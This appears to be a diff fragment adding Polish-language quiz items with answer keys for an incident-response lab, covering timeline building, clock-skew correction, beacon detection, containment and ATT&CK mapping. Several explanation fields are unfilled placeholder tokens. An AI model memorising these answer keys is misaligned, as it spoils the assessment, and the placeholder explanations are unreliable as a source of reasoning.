+      "question": "Analityk eskalował dopiero po ukończeniu pełnej osi czasu — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zdalne wykonanie kodu w aplikacji",
+        "B": "Zwykłe wdrożenie",
+        "C": "Uprawniony skan podatności",
+        "D": "Zbyt późna eskalacja"
+      },
+      "correct": "D",
+      "explanation": "STEP_BY_STEP.",
+      "code": "Powłokę z java było widać ponad godzinę przed wyciekiem."
+    },
+    {
+      "question": "Analityk eskalował dopiero po ukończeniu pełnej osi czasu — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Zgłoszenie skanu z adresem i godziną",
+        "B": "Czas od pierwszego mocnego dowodu do zgłoszenia",
+        "C": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "D": "Żądania HTTP do tego hosta z tej samej sekundy"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. STEP_BY_STEP.",
+      "code": "Powłokę z java było widać ponad godzinę przed wyciekiem."
+    },
+    {
+      "question": "Analityk eskalował dopiero po ukończeniu pełnej osi czasu — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Powłoka z java eskalowana od razu, oś uzupełniana równolegle",
+        "B": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "C": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "D": "Reguła patrzy na rodzica java, a nie na każdą powłokę"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. STEP_BY_STEP.",
+      "code": "Powłokę z java było widać ponad godzinę przed wyciekiem."
+    },
+    {
+      "question": "W raporcie napisano „atak z kraju X” — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Uprawniony skan podatności",
+        "B": "Zdalne wykonanie kodu w aplikacji",
+        "C": "Zwykłe wdrożenie",
+        "D": "Nieuprawnione przypisanie sprawcy"
+      },
+      "correct": "D",
+      "explanation": "CODE_WRONG.",
+      "code": "Jedyny dowód to geolokalizacja adresu IP."
+    },
+    {
+      "question": "W raporcie napisano „atak z kraju X” — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "B": "Zgłoszenie skanu z adresem i godziną",
+        "C": "Niezależne dowody wykraczające poza adres",
+        "D": "Żądania HTTP do tego hosta z tej samej sekundy"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. CODE_WRONG.",
+      "code": "Jedyny dowód to geolokalizacja adresu IP."
+    },
+    {
+      "question": "W raporcie napisano „atak z kraju X” — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "B": "Raport podaje adres bez przypisywania narodowości",
+        "C": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "D": "Reguła patrzy na rodzica java, a nie na każdą powłokę"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. CODE_WRONG.",
+      "code": "Jedyny dowód to geolokalizacja adresu IP."
+    },
+    {
+      "question": "Nie można powiązać żądania POST z wyjątkiem w aplikacji — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Brak identyfikatora korelacji",
+        "B": "Zdalne wykonanie kodu w aplikacji",
+        "C": "Zwykłe wdrożenie",
+        "D": "Uprawniony skan podatności"
+      },
+      "correct": "A",
+      "explanation": "NOTE.",
+      "code": "Log web i log aplikacji nie mają wspólnego pola."
+    },
+    {
+      "question": "Nie można powiązać żądania POST z wyjątkiem w aplikacji — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "B": "Zgłoszenie skanu z adresem i godziną",
+        "C": "Propagacja trace.id przez proxy i aplikację",
+        "D": "Zgłoszenie wdrożenia i proces nadrzędny"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. NOTE.",
+      "code": "Log web i log aplikacji nie mają wspólnego pola."
+    },
+    {
+      "question": "Nie można powiązać żądania POST z wyjątkiem w aplikacji — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "B": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "C": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "D": "Jedno zapytanie po trace.id łączy oba logi"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. NOTE.",
+      "code": "Log web i log aplikacji nie mają wspólnego pola."
+    },
+    {
+      "question": "Ile zdarzeń było w mini-SIEM labu?",
+      "options": {
+        "A": "439",
+        "B": "29 105",
+        "C": "14 491",
+        "D": "2 412"
+      },
+      "correct": "B",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Na którym hoście zaczął się incydent?",
+      "options": {
+        "A": "db-01",
+        "B": "raporty-01",
+        "C": "sklep-api-1",
+        "D": "sklep-api-2"
+      },
+      "correct": "C",
+      "explanation": "Lab."
+    },
+    {
+      "question": "O której java uruchomiła powłokę?",
+      "options": {
+        "A": "09:41:08",
+        "B": "11:08:46",
+        "C": "10:20:04",
+        "D": "09:12:00"
+      },
+      "correct": "A",
+      "explanation": "Lab: oś czasu."
+    },
+    {
+      "question": "O ile spóźniał się zegar db-01?",
+      "options": {
+        "A": "70 minut",
+        "B": "1 godzinę",
+        "C": "7 sekund",
+        "D": "7 minut"
+      },
+      "correct": "D",
+      "explanation": "Lab: zegar."
+    },
+    {
+      "question": "Jak wyznaczono przesunięcie zegara?",
+      "options": {
+        "A": "Z czasu ostatniej kopii",
+        "B": "Z rozmiaru logów",
+        "C": "Z połączeń zapisanych po obu stronach",
+        "D": "Z adresu strefy DNS"
+      },
+      "correct": "C",
+      "explanation": "Lab: zegar."
+    },
+    {
+      "question": "Ile wierszy odczytało konto raport z przejętego hosta?",
+      "options": {
+        "A": "180 000",
+        "B": "48 000",
+        "C": "6 652",
+        "D": "142 330"
+      },
+      "correct": "D",
+      "explanation": "Lab: H6."
+    },
+    {
+      "question": "Ile danych wysłano do 203.0.113.80?",
+      "options": {
+        "A": "4,8 GB",
+        "B": "47,5 MB",
+        "C": "142 MB",
+        "D": "2 MB"
+      },
+      "correct": "B",
+      "explanation": "Lab: H7."
+    },
+    {
+      "question": "Które połączenie było bardziej regularne?",
+      "options": {
+        "A": "Legalny monitoring",
+        "B": "Skan podatności",
+        "C": "Kopia bazy",
+        "D": "Beacon atakującego"
+      },
+      "correct": "A",
+      "explanation": "Lab: H5."
+    },
+    {
+      "question": "Jakie odchylenie odstępów miał beacon?",
+      "options": {
+        "A": "60 s",
+        "B": "4,4 s",
+        "C": "15 s",
+        "D": "0,4 s"
+      },
+      "correct": "B",
+      "explanation": "Lab: H5."
+    },
+    {
+      "question": "Ile minut minęło od powłoki do pierwszego dużego odczytu?",
+      "options": {
+        "A": "87,6",
+        "B": "63,9",
+        "C": "42,9",
+        "D": "7"
+      },
+      "correct": "C",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Ile minut minęło od powłoki do początku wyprowadzania danych?",
+      "options": {
+        "A": "63,9",
+        "B": "14",
+        "C": "42,9",
+        "D": "1"
+      },
+      "correct": "A",
+      "explanation": "Lab."
+    },
+    {
+      "question": "Z którego hosta zwykle pracowało konto raport?",
+      "options": {
+        "A": "sklep-api-1",
+        "B": "ci-01",
+        "C": "db-01",
+        "D": "raporty-01"
+      },
+      "correct": "D",
+      "explanation": "Lab: H6."
+    },
+    {
+      "question": "Co było największym transferem z serwera?",
+      "options": {
+        "A": "Monitoring",
+        "B": "Legalna kopia bazy",
+        "C": "Skan",
+        "D": "Wyprowadzenie danych"
+      },
+      "correct": "B",
+      "explanation": "Lab: H7."
+    },
+    {
+      "question": "Która funkcja SQL porównuje wiersz z poprzednim w oknie?",
+      "options": {
+        "A": "LAG",
+        "B": "COUNT",
+        "C": "SUM",
+        "D": "HAVING"
+      },
+      "correct": "A",
+      "explanation": "CODE_PRACTICAL."
+    },
+    {
+      "question": "Co oznacza pivot w śledztwie?",
+      "options": {
+        "A": "Restart serwera",
+        "B": "Zmianę strefy czasowej",
+        "C": "Usunięcie alertu",
+        "D": "Przejście od jednej encji do powiązanej"
+      },
+      "correct": "D",
+      "explanation": "DEFINITION."
+    },
+    {
+      "question": "Co zrobić najpierw z przejętym serwerem?",
+      "options": {
+        "A": "Zrestartować",
+        "B": "Usunąć pliki z /tmp",
+        "C": "Odizolować sieciowo, zachowując pamięć",
+        "D": "Zmienić hasło i zostawić w sieci"
+      },
+      "correct": "C",
+      "explanation": "PITFALL."
+    },
+    {
+      "question": "Dlaczego liczba wierszy nie jest liczbą osób?",
+      "options": {
+        "A": "Zegar był przesunięty",
+        "B": "Wiersze mogą się powtarzać w zapytaniach",
+        "C": "Każda osoba ma 1000 wierszy",
+        "D": "Baza liczy wiersze losowo"
+      },
+      "correct": "B",
+      "explanation": "USAGE."
+    },
+    {
+      "question": "Co wskazuje źródło hasła konta raport?",
+      "options": {
+        "A": "Nazwa domeny",
+        "B": "Skan portów",
+        "C": "Polecenie env wykonane przed jego użyciem",
+        "D": "Kopia bazy"
+      },
+      "correct": "C",
+      "explanation": "USAGE."
+    },
+    {
+      "question": "Co z raportu jest wnioskiem, a nie faktem?",
+      "options": {
+        "A": "Że wysłano 47,5 MB",
+        "B": "Że konto raport czytało bazę",
+        "C": "Że java uruchomiła powłokę",
+        "D": "Że wysłane dane to odczytane rekordy"
+      },
+      "correct": "D",
+      "explanation": "USAGE."
+    },
+    {
+      "question": "Co najskuteczniej zatrzymałoby beacon na poziomie sieci?",
+      "options": {
+        "A": "Lista dozwolonych połączeń wychodzących",
+        "B": "Większy dysk na logi",
+        "C": "Nowa wersja przeglądarki",
+        "D": "Dłuższe hasło konta raport"
+      },
+      "correct": "A",
+      "explanation": "NOTE."
+    },
+    {
+      "question": "Która encja łączy powłokę, beacon i odczyt bazy?",
+      "options": {
+        "A": "ci-01",
+        "B": "sklep-api-1",
+        "C": "10.20.9.9",
+        "D": "raporty-01"
+      },
+      "correct": "B",
+      "explanation": "Lab.",
+      "code": "Zadanie główne: znajdź incydent w danych labu i zbuduj oś czasu."
+    },
+    {
+      "question": "Ile legalnych, mylących procesów ukryto w danych?",
+      "options": {
+        "A": "4",
+        "B": "1",
+        "C": "0",
+        "D": "9"
+      },
+      "correct": "A",
+      "explanation": "Skaner, wdrożenie, monitoring, kopia.",
+      "code": "Zadanie główne: znajdź incydent w danych labu i zbuduj oś czasu."
+    },
+    {
+      "question": "Dlaczego użyć mediany różnic?",
+      "options": {
+        "A": "Usuwa strefy czasowe",
+        "B": "Jest zawsze równa zeru",
+        "C": "Nie wymaga danych",
+        "D": "Jest odporna na pojedyncze błędne pary"
+      },
+      "correct": "D",
+      "explanation": "Drill.",
+      "code": "Wyznacz przesunięcie zegara db-01 i popraw czas logowania."
+    },
+    {
+      "question": "Co zrobić z oryginalnym czasem w logu?",
+      "options": {
+        "A": "Usunąć",
+        "B": "Przenieść do nazwy pliku",
+        "C": "Zachować i dodać osobne pole z korektą",
+        "D": "Nadpisać"
+      },
+      "correct": "C",
+      "explanation": "Drill.",
+      "code": "Wyznacz przesunięcie zegara db-01 i popraw czas logowania."
+    },
+    {
+      "question": "Co najmocniej odróżnia beacon w labie?",
+      "options": {
+        "A": "Średnia 60 s",
+        "B": "Mały rozmiar pakietów",
+        "C": "Nowy cel, jeden host i początek po pobraniu pliku",
+        "D": "Port 443"
+      },
+      "correct": "C",
+      "explanation": "Drill.",
+      "code": "Odróżnij beacon od monitoringu bez znajomości odpowiedzi."
+    },
+    {
+      "question": "Po co atakujący dodaje losowe odchylenie?",
+      "options": {
+        "A": "Żeby ukryć regularność",
+        "B": "Wymaga tego TLS",
+        "C": "Żeby ustawić zegar",
+        "D": "Żeby zwiększyć transfer"
+      },
+      "correct": "A",
+      "explanation": "Drill.",
+      "code": "Odróżnij beacon od monitoringu bez znajomości odpowiedzi."
+    },
+    {
+      "question": "Co osiągnęłaby izolacja o 10:06?",
+      "options": {
+        "A": "Tylko zatrzymanie kopii",
+        "B": "Naprawę podatności",
+        "C": "Nic, dane już wyszły",
+        "D": "Zatrzymanie przed odczytem bazy"
+      },
+      "correct": "D",
+      "explanation": "Drill.",
+      "code": "Oceń, w którym momencie dało się zatrzymać atak i co by to dało."
+    },
+    {
+      "question": "Która reguła dała najwcześniejszy mocny sygnał?",
+      "options": {
+        "A": "Duży transfer",
+        "B": "Powłoka uruchomiona przez java",
+        "C": "Kopia bazy",
+        "D": "Nowy host konta"
+      },
+      "correct": "B",
+      "explanation": "Lab: H2.",
+      "code": "Oceń, w którym momencie dało się zatrzymać atak i co by to dało."
+    },
+    {
+      "question": "Dlaczego wyłączyć import także na sklep-api-2?",
+      "options": {
+        "A": "Działa tam ten sam podatny kod",
+        "B": "Znaleziono tam powłokę",
+        "C": "To serwer bazy",
+        "D": "Ma zły zegar"
+      },
+      "correct": "A",
+      "explanation": "Drill.",
+      "code": "Ułóż kolejność działań: wymiana haseł, izolacja, zrzut pamięci, blokada domeny, odtworzenie hosta, poprawka importu."
+    },
+    {
+      "question": "Kiedy odtworzyć host z czystego obrazu?",
+      "options": {
+        "A": "Natychmiast po alercie",
+        "B": "Przed zrzutem pamięci",
+        "C": "Po zabezpieczeniu dowodów i poprawce",
+        "D": "Nigdy"
+      },
+      "correct": "C",
+      "explanation": "Drill.",
+      "code": "Ułóż kolejność działań: wymiana haseł, izolacja, zrzut pamięci, blokada domeny, odtworzenie hosta, poprawka importu."
+    },
+    {
+      "question": "Jaki test jest ujemny dla tej reguły?",
+      "options": {
+        "A": "Powłoka bash z java",
+        "B": "Polecenie env z java",
+        "C": "ProcessBuilder z sh w aplikacji",
+        "D": "Powłoka uruchomiona przez ci-agent"
+      },
+      "correct": "D",
+      "explanation": "Drill.",
+      "code": "Napisz regułę alertu dla powłoki z java i dwa testy: dodatni oraz ujemny."
+    },
+    {
+      "question": "Czego reguła nie wykryje?",
+      "options": {
+        "A": "Polecenia id",
+        "B": "Kodu działającego w samej JVM",
+        "C": "Powłoki dash",
+        "D": "Procesu z ProcessBuilder"
+      },
+      "correct": "B",
+      "explanation": "Drill.",
+      "code": "Napisz regułę alertu dla powłoki z java i dwa testy: dodatni oraz ujemny."
+    },
+    {
+      "question": "Ile wierszy objęły trzy duże odczyty?",
+      "options": {
+        "A": "48 000",
+        "B": "142 210",
+        "C": "180 000",
+        "D": "6 652"
+      },
+      "correct": "B",
+      "explanation": "48 000 + 48 000 + 46 210.",
+      "code": "Ustal możliwy zakres danych osobowych i przygotuj fakty dla inspektora ochrony danych."
+    },
+    {
+      "question": "Co zrobić, gdy liczba osób nie jest jeszcze znana?",
+      "options": {
+        "A": "Czekać do końca analizy",
+        "B": "Nie zgłaszać",
+        "C": "Podać liczbę wierszy jako osoby",
+        "D": "Przekazać znane fakty i uzupełnić później"
+      },
+      "correct": "D",
+      "explanation": "RODO art. 33 ust. 4.",
+      "code": "Ustal możliwy zakres danych osobowych i przygotuj fakty dla inspektora ochrony danych."
+    },
+    {
+      "question": "Co zatrzymałoby konto raport na sklep-api-1?",
+      "options": {
+        "A": "Ograniczenie konta do hosta raporty-01",
+        "B": "Dłuższy czas logów",
+        "C": "Nowy certyfikat TLS",
+        "D": "Większa pula połączeń"
+      },
+      "correct": "A",
+      "explanation": "Drill.",
+      "code": "Wskaż w kodzie i wdrożeniu usługi pięć zmian, które przerwałyby łańcuch ataku."
+    },
+    {
+      "question": "Co utrudnia uruchomienie pobranego pliku z /tmp?",
+      "options": {
+        "A": "Zmiana portu HTTP",
+        "B": "Kompresja logów",
+        "C": "Montowanie /tmp z opcją noexec",
+        "D": "Wyłączenie DNSSEC"
+      },
+      "correct": "C",
+      "explanation": "Drill.",
+      "code": "Wskaż w kodzie i wdrożeniu usługi pięć zmian, które przerwałyby łańcuch ataku."
+    },
+    {
+      "question": "Czego musi mieć każde działanie po incydencie?",
+      "options": {
+        "A": "Nowego narzędzia",
+        "B": "Właściciela i terminu",
+        "C": "Winnego",
+        "D": "Zgody atakującego"
+      },
+      "correct": "B",
+      "explanation": "Drill.",
+      "code": "Przeprowadź przegląd po incydencie bez szukania winnych."
+    },
+    {
+      "question": "Jak sprawdzić, że wnioski wdrożono?",
+      "options": {
+        "A": "Policzyć slajdy",
+        "B": "Zamknąć zgłoszenie",
+        "C": "Wyłączyć regułę",
+        "D": "Powtórzyć symulację tego ataku"
+      },
+      "correct": "D",
+      "explanation": "Drill.",
+      "code": "Przeprowadź przegląd po incydencie bez szukania winnych."
+    },
+    {
+      "question": "Która technika opisuje wejście przez publiczną aplikację?",
+      "options": {
+        "A": "T1190",
+        "B": "T1595",
+        "C": "T1041",
+        "D": "T1105"
+      },
+      "correct": "A",
+      "explanation": "ATT&CK.",
+      "code": "Przypisz etapy incydentu do technik MITRE ATT&CK i oceń pewność."
+    },
+    {
+      "question": "Dlaczego T1041 pasuje do wyprowadzenia danych?",
+      "options": {
+        "A": "Użyto poczty",
+        "B": "Dane były małe",
+        "C": "Użyto tego samego adresu co do sterowania",
+        "D": "Był to port 5432"
+      },
+      "correct": "C",
+      "explanation": "Lab.",
+      "code": "Przypisz etapy incydentu do technik MITRE ATT&CK i oceń pewność."
+    }
+  ]
 }
